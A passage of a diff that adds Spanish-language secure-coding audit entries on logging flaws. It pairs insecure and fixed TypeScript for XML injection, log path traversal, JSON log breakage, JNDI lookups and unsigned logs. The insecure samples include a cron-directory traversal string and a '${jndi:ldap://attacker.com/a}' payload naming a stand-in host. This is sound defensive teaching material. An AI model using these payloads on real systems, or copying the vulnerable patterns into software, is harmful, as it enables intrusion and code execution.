+  const xmlPayload = `<log><user>${userId}</user><data>${data}</data></log>`;
+  xmlLogger.write(xmlPayload);
+}
+Código Seguro (TypeScript):
+TypeScript
+function escapeXml(unsafe: string): string {
+  return unsafe.replace(/[<>&'"]/g, (c) => {
+    switch (c) {
+      case '<': return '&lt;';
+      case '>': return '&gt;';
+      case '&': return '&amp;';
+      case '\'': return '&apos;';
+      case '"': return '&quot;';
+      default: return c;
+    }
+  });
+}
+function logXmlMessageSecure(userId: string, data: string) {
+  const safeUserId = escapeXml(userId);
+  const safeData = escapeXml(data);
+  // BIEN: Generación con entidades escapadas de manera estricta
+  const xmlPayload = `<log><user>${safeUserId}</user><data>${safeData}</data></log>`;
+  xmlLogger.write(xmlPayload);
+}
+PA-08-01-1417 (AUDIT-LOG-INJ-0017) — Redirección e Inyección de Rutas de Archivos (Insecure Log Appender Path Redirection)
+Severidad: CRÍTICO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Si un sistema permite que parámetros dinámicos proporcionados por el cliente (ej. un identificador de inquilino o tenant) configuren directamente el nombre del archivo o la ruta física de almacenamiento de los logs, un atacante puede explotar secuencias de salto de directorio (Path Traversal, ej. ../../). Esto le permite redirigir el destino del archivo de logs para sobreescribir archivos críticos de configuración del sistema operativo (.bashrc, cronjobs, etc.) y lograr ejecución de código o escalar privilegios.
+2. Puntos Clave de Verificación (Checklist)
+Asegurar que la ruta base y el nombre de destino físico de los archivos de registro estén definidos estrictamente mediante constantes globales y seguras del backend.
+Validar que los parámetros de entrada utilizados para separar directorios lógicos de inquilinos se comparen contra una lista blanca rígida y de caracteres exclusivamente alfanuméricos.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Identificar la instanciación de transportes de archivos físicos (new winston.transports.File({ filename: ... })) donde la ruta se construya utilizando variables dinámicas provenientes de llamadas externas.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.get('/log-action', (req, res) => {
+  const tenantId = req.query.tenantId; // Ej: "../../../../etc/cron.d/malicious_cron"
+  // MAL: Se configura dinámicamente el destino físico del archivo usando parámetros manipulables
+  const userLogger = new winston.transports.File({ filename: `/var/log/app/${tenantId}.log` });
+  logger.add(userLogger);
+  logger.info('Action performed');
+  res.send('Logged');
+});
+Código Seguro (TypeScript):
+TypeScript
+const ALLOWED_TENANTS = new Set(['tenant_alpha', 'tenant_beta', 'tenant_gamma']);
+app.get('/log-action', (req, res) => {
+  const tenantId = String(req.query.tenantId || '');
+  // BIEN: Validación rígida de inquilino contra lista de control estricta
+  if (!ALLOWED_TENANTS.has(tenantId)) {
+    return res.status(400).send('Invalid Tenant ID');
+  }
+  // BIEN: Ruta construida con valores saneados, impidiendo cualquier salto de directorio
+  const userLogger = new winston.transports.File({ filename: `/var/log/app/${tenantId}.log` });
+  logger.add(userLogger);
+  logger.info('Action performed');
+  res.send('Logged');
+});
+PA-08-01-1418 (AUDIT-LOG-INJ-0018) — Ruptura de Árboles de Parseo JSON por Caracteres de Escape en Loggers Estructurados
+Severidad: MEDIO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Aunque la mayoría de los motores de registro estructurados en JSON automatizan el escape de secuencias básicas, el procesado de estructuras de control que contienen diagonales inversas recursivas (\\), saltos de línea combinados, o comillas mal balanceadas puede comprometer la sintaxis del JSON final impreso. Los motores SIEM de ingesta centralizados (como Logstash, Fluentd o Splunk JSON parsers) descartarán de forma inmediata las trazas mal formadas si no consiguen interpretar el árbol JSON de forma estricta, permitiendo al atacante inhabilitar el registro del flujo posterior de peticiones.
+2. Puntos Clave de Verificación (Checklist)
+Validar que los buffers y strings dinámicos que presenten estructuras complejas de codificación (como expresiones en formato de escapado múltiple) se validen con serializadores JSON robustos y probados antes de su escritura final.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Detectar la composición manual de strings con formato JSON ("{\"data\":\"" + input + "\"}") para alimentar invocaciones del logger.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+function logStructuredManual(userInput: string) {
+  // MAL: Construcción manual de cadena JSON. Si userInput contiene comillas dobles o caracteres de escape,
+  // generará un JSON inválido en la línea de salida que romperá los motores del SIEM.
+  logger.info(`{"status":"error", "details":"${userInput}"}`);
+}
+Código Seguro (TypeScript):
+TypeScript
+function logStructuredSecure(userInput: string) {
+  const cleanInput = String(userInput || '').replace(/[\r\n]/g, ' ');
+  // BIEN: Delegar la estructuración a un serializador robusto (JSON.stringify o Pino nativo)
+  logger.info({
+    status: 'error',
+    details: cleanInput
+  });
+}
+PA-08-01-1419 (AUDIT-LOG-INJ-0019) — Inyección LDAP/JNDI en Registros de Eventos (Vectores Similares a Log4Shell)
+Severidad: CRÍTICO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Aunque Node.js es inmune de forma directa a la ejecución remota de código provocada por deserialización JNDI/LDAP nativa de Java, muchos entornos empresariales utilizan arquitecturas híbridas donde los microservicios de JavaScript envían registros crudos a un recolector o middleware escrito en Java que gestiona búsquedas o indexaciones dinámicas (ej. Elasticsearch, Apache Log4j o pasarelas de monitorización). El envío directo de expresiones de invocación dinámica del tipo ${jndi:ldap:...} o ${sys:username} expone a los servicios aguas abajo de la infraestructura a ataques catastróficos de Ejecución de Código Remoto (RCE).
+2. Puntos Clave de Verificación (Checklist)
+Desinfectar y restringir de forma mandatoria la presencia de la secuencia inicial de inyección de patrones dinámicos de variables (${) en cualquier variable externa registrada.
+3. Patrón de Validación Automatizable (AST / Regex)
+Regex Fallback: /\$\{/g (Para buscar patrones de inyección de expresiones interpoladas en el contenido de entrada).
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.post('/auth-test', (req, res) => {
+  const lookupHeader = req.headers['user-agent']; // Ej: "${jndi:ldap://attacker.com/a}"
+  // MAL: Se registra una cabecera de petición externa que contiene expresiones JNDI críticas
+  // que comprometerán el recolector centralizado Java de la organización.
+  logger.warn(`Failed login attempt with User-Agent: ${lookupHeader}`);
+  res.status(401).send('Auth Failed');
+});
+Código Seguro (TypeScript):
+TypeScript
+app.post('/auth-test', (req, res) => {
+  const rawHeader = String(req.headers['user-agent'] || '');
+  // BIEN: Reemplazar o desinfectar el token de apertura de expresiones dinámicas "${"
+  const cleanHeader = rawHeader.replace(/\$\{/g, '_${');
+  logger.warn(`Failed login attempt with User-Agent: ${cleanHeader}`);
+  res.status(401).send('Auth Failed');
+});
+PA-08-01-1420 (AUDIT-LOG-INJ-0020) — Ausencia de Firmado Criptográfico y Detección de Modificación de Registros
+Severidad: CRÍTICO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Cuando un sistema almacena registros localmente o los transmite mediante transportes en tiempo plano, un atacante que consiga acceso de administrador o logre privilegios parciales en el host del servidor puede editar, modificar, alterar de forma retroactiva o eliminar las líneas de logs físicas que registran sus huellas. La ausencia de un mecanismo de firma criptográfica y encadenamiento secuencial de hash (Hash Chaining) impide auditar y determinar si los registros originales han sufrido alteraciones no autorizadas en su ciclo de vida.
+2. Puntos Clave de Verificación (Checklist)
+Garantizar el encadenamiento criptográfico del hash de la línea anterior con la actual (Hash Chaining) para crear un histórico inmutable a nivel de aplicación.
+Implementar firmas criptográficas asimétricas o de clave simétrica fuerte (HMAC) en registros de transacciones financieras o de seguridad crítica.
+Desviar de forma inmediata e irreversible los eventos de log hacia servidores de almacenamiento remoto no direccionables por la misma instancia del host (ej. Syslog/SIEM inmutables con permisos de "sólo escritura").
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Analizar la arquitectura de almacenamiento de logs de seguridad y corroborar la presencia de mecanismos de firma, sellado de tiempo criptográfico o transmisión unidireccional no reversible de registros de auditoría.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+import { appendFileSync } from 'fs';
+function writeTransactionLog(transactionId: string, amount: number) {
+  // MAL: El log se escribe de forma plana en un archivo local sin ninguna verificación de integridad.
+  // Cualquier persona con acceso al servidor puede editar la cantidad del log sin levantar sospechas.
+  const entry = `TX_ID: ${transactionId} | AMOUNT: ${amount}\n`;
+  appendFileSync('/var/log/app/transactions.log', entry);
+}
+Código Seguro (TypeScript / Hash Chaining & HMAC Integration):
+TypeScript
+import { appendFileSync, readFileSync } from 'fs';
+import crypto from 'crypto';
+const LOG_SIGNING_KEY = process.env.LOG_SIGNING_KEY; // Clave de alta entropía del entorno
+if (!LOG_SIGNING_KEY) throw new Error('MissingLogSigningKey');
+function getLatestLogHash(): string {
+  try {
+    const lines = readFileSync('/var/log/app/transactions.log', 'utf8').trim().split('\n');
+    if (lines.length === 0 || lines[0] === "") return '00000000000000000000000000000000';
+    const lastLine = lines[lines.length - 1];
+    const parts = lastLine.split(' | HASH: ');
+    return parts.length > 1 ? parts[1] : '00000000000000000000000000000000';
+  } catch (error) {
+    return '00000000000000000000000000000000'; // Inicializador por defecto si el archivo no existe
+  }
+}
+function writeTransactionLogSecure(transactionId: string, amount: number) {
+  const previousHash = getLatestLogHash();
+  const rawEntry = `TX_ID: ${transactionId} | AMOUNT: ${amount} | PREV_HASH: ${previousHash}`;
+  // BIEN: Firma criptográfica HMAC que asegura la inmutabilidad de la cadena completa de logs
+  const hmac = crypto.createHmac('sha256', LOG_SIGNING_KEY);
+  hmac.update(rawEntry);
+  const signature = hmac.digest('hex');
+  const finalEntry = `${rawEntry} | HASH: ${signature}\n`;
+  appendFileSync('/var/log/app/transactions.log', finalEntry);
+}
